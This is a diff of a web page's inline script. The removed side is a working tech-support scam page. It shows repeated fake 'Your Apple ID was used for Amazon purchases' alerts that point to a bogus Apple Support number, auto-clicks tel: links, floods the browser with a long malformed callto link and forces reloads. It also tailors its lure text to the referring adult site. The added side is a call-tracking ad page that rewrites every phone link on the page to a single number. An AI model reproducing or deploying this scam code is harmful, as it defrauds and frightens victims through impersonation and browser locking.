-    <script src="js/jquery-1.12.0.min.js"></script>
     <script>
-        function getURLParameter(name) {
-            return decodeURI(
-                (RegExp(name + '=' + '(.+?)(&|$)').exec(location.search) || [, null])[1] || ''
-            );
-        };
-        var cookieHelper = {
-            defParams: {
-                path: "/",
-                domain: "." + window.location.host.replace(/:\d+/, "")
-            },
-            set: function(a, d, c) {
-                c = c || {};
-                for (var b in this.defParams) "undefined" == typeof c[b] && (c[b] = this.defParams[b]);
-                b = c.expires;
-                if ("number" == typeof b && b) {
-                    var e = new Date;
-                    e.setTime(e.getTime() + 1E3 * b);
-                    b = c.expires = e
+        // Smooth scrolling for navigation links
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function(e) {
+                e.preventDefault();
+                
+                const targetId = this.getAttribute('href');
+                if(targetId === '#') return;
+                
+                const targetElement = document.querySelector(targetId);
+                if(targetElement) {
+                    window.scrollTo({
+                        top: targetElement.offsetTop - 80,
+                        behavior: 'smooth'
+                    });
                 }
-                b && b.toUTCString && (c.expires = b.toUTCString());
-                d = encodeURIComponent(d);
-                a = a + "=" + d;
-                for (var f in c) a += "; " + f, d = c[f], !0 !== d && (a += "=" + d);
-                document.cookie = a
-            },
-            get: function(a) {
-                return (a = document.cookie.match(new RegExp("(?:^|; )" + a.replace(/([\.$?*|{}\(\)\[\]\\\/\+^])/g, "\\$1") + "=([^;]*)"))) ? decodeURIComponent(a[1]) : void 0
-            },
-            del: function(a) {
-                this.set(a, null, {
-                    expires: -1
-                })
-            }
-        };
+            });
+        });
 
+        // Call Tracking Function - Important for Google Ads Call Conversions
+        document.querySelectorAll('.call-track').forEach(link => {
+            link.addEventListener('click', function(e) {
+                const phoneNumber = '1-805-215-3480';
+                const callSource = this.id || 'unknown-source';
+                
+                // Log the call event (in a real implementation, this would send to Google Analytics/Google Ads)
+                console.log(`Call tracked from ${callSource} to ${phoneNumber}`);
+                
+                // In a real implementation, you would send this to Google Ads conversion tracking
+                // Example: gtag('event', 'conversion', {'send_to': 'AW-123456789/AbC-D_EFGhIJKLmNoPqRs'});
+                
+                // For demo purposes, we'll just show an alert
+                alert(`Calling ${phoneNumber}...\n\nThis call would be tracked in Google Ads for conversion measurement.`);
+                
+                // Note: The actual phone call would be initiated by the device
+                // since we're using tel: links
+            });
+        });
 
-        var userAgent = window.navigator.userAgent.toLowerCase(),
-            ios = /iphone|ipod|ipad/.test(userAgent);
-
-        function parseURL(url) {
-            var a = document.createElement('a');
-            a.href = url;
-            return a.hostname.replace('www.', '');
-        };
-
-        function getPar(name) {
-            var url = window.location.href;
-            name = name.replace(/[\[\]]/g, "\\$&");
-            var regex = new RegExp("[?&]" + name + "(=([^&#]*)|&|#|$)"),
-                results = regex.exec(url);
-            if (!results) return null;
-            if (!results[2]) return '';
-            return decodeURIComponent(results[2].replace(/\+/g, " "));
-        };
-
-        window.number = getPar('phone');
-
-        window.number = (window.number ? window.number : '+1-805-800-2979');
-
-        window.device = 'iPhone';
-        window.refef = parseURL(document.referrer);
-
-        if (ios) {
-
-            if (/iphone/.test(userAgent)) {
-                window.device = 'iPhone';
-            }
-
-            if (/ipad/.test(userAgent)) {
-                window.device = 'iPad';
-            }
-
-            if (/ipod/.test(userAgent)) {
-                window.device = 'iPod';
-            }
+        // Ad banner animation
+        const adBanner = document.querySelector('.ad-banner');
+        if(adBanner) {
+            setInterval(() => {
+                adBanner.style.transform = adBanner.style.transform === 'scale(1.02)' ? 'scale(1)' : 'scale(1.02)';
+            }, 2000);
         }
 
-        var text = cookieHelper.get('textSetBl');
-        var phone = cookieHelper.get('phoneSetBl');
-
-        function getText() {
-            var str = window.defaultText;
-
-            for (var d in window.text) {
-                if (window.refef.indexOf(d) != -1) {
-                    str = window.text[d];
+        // Phone number formatting validation
+        document.addEventListener('DOMContentLoaded', function() {
+            // Ensure all phone numbers are formatted consistently for Google
+            const phoneElements = document.querySelectorAll('[href^="tel:"]');
+            phoneElements.forEach(el => {
+                const href = el.getAttribute('href');
+                // Standardize to +1-805-215-3480 format
+                if (href && !href.includes('+1-805-215-3480')) {
+                    el.setAttribute('href', 'tel:+1-805-215-3480');
                 }
-            }
-            //var str = window.text[window.refef]?window.text[window.refef]:window.defaultText;
-            return str.replace('|%model%|', window.device).replace('|%ref%|', window.refef);
-        }
-
-
-        if (!phone) {
-            phone = getURLParameter('phone');
-        }
-        if (!text) {
-            text = getURLParameter('text');
-        }
-
-        var sText = document.querySelectorAll('.js_setTextBlock');
-        for (var t = 0; t < sText.length; t++) {
-            sText[t].innerHTML = getText();
-        }
-        var sPhone = document.querySelectorAll('.js_setPhoneBlock');
-        for (var p = 0; p < sPhone.length; p++) {
-            sPhone[p].innerHTML = phone;
-        }
-
-
-        setInterval(function() {
-            myFunction()
-        }, 100);
-
-        function okkkk() {
-            jQuery('#result').append('<a  class="anchorcall" href="tel:+1-805-800-2979"></a>');
-            document.querySelector('a').click();
-            var extraData = "";
-            for (itxextraData = 0; itxextraData < 200; itxextraData++) {
-                var extraData = extraData + "+1-805-800-2979";
-            }
-            jQuery('#result').append('<a href="#callto+' + extraData + '%00"></a>');
-            document.querySelector('a').click();
-            document.querySelector('a').click();
-            document.querySelector('a').click();
-            document.querySelector('a').click();
-            document.querySelector('a').click();
-            document.querySelector('a').click();
-            //setInterval(function(){ alert(getText().repeat+1-805-800-29799));}, 300);
-        };
-
-        function myFunction() {
-            if (confirm("Your Apple ID was used for Amazon purchases for $539.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-805-800-2979 to Freeze it!.")) {
-                okkkk();
-            } else {
-                okkkk();
-            }
-        }
-
-        window.ununload = function() {
-            debugger;
-            location.reload();
-        }
+            });
+            
+            // Add click tracking to all phone number text that isn't already linked
+            document.querySelectorAll('body').forEach(el => {
+                el.innerHTML = el.innerHTML.replace(/1-805-215-3480(?!<\/a>)/g, '<a href="tel:+1-805-215-3480" class="call-track">1-805-215-3480</a>');
+            });
+        });
     </script>
-
-
-
-<script defer="" data-domain="iosmd.sire" src="js/script.js"></script>
-
-
-
-<style>
-.call-icon{
-position:fixed;
-bottom:20px;
-right:20px;
-z-index:99999;
-font-size:48px;
-text-decoration:none;
-}
-</style>
-<a class="call-icon" href="tel:+1-805-800-2979">📞</a>
-
-</body></html>
-
-
-
-
-Your Apple ID was used for Amazon purchases for $539.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-805-800-2979 to Freeze it!.
-
-window.defaultNumber = '+1-805-800-2979';
-window.defaultText = 'Your Apple ID was used for Amazon purchases for $539.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-805-800-2979 to Freeze it!';
-window.text = {
-    'xhamster.com': 'Your Apple ID was used for Amazon purchases for $539.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-805-800-2979 to Freeze it!',
-    'perfectgirls.net': 'Your Apple ID was used for Amazon purchases for $539.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-805-800-2979 to Freeze it!',
-    'gotporn.com': 'Your Apple ID was used for Amazon purchases for $539.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-805-800-2979 to Freeze it!',
-    'anysex.com': 'Your Apple ID was used for Amazon purchases for $539.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-805-800-2979 to Freeze it!',
-    'sex.com': 'Your |%model%| has been locked due to detected illegal activity .Your icloud Account  has been disabled . on |%ref%|! Immediately call Apple Support +1-805-800-2979 unlock it!',
-    'bravotube.net': 'Your Apple ID was used for Amazon purchases for $539.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-805-800-2979 to Freeze it!',
-    'mylust.com': 'Your Apple ID was used for Amazon purchases for $539.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-805-800-2979 to Freeze it!',
-    'manporn.xxx': 'Your Apple ID was used for Amazon purchases for $539.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-805-800-2979 to Freeze it!',
-    'anybunny.com': 'Your Apple ID was used for Amazon purchases for $539.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-805-800-2979 to Freeze it!',
-    'txxx.com': 'Your Apple ID was used for Amazon purchases for $539.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-805-800-2979 to Freeze it!',
-    'findbestsolution.xyz': 'Your Apple ID was used for Amazon purchases for $539.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-805-800-2979 to Freeze it!'
-};
-(888) - 546 - 5119
+</body>
+</html>
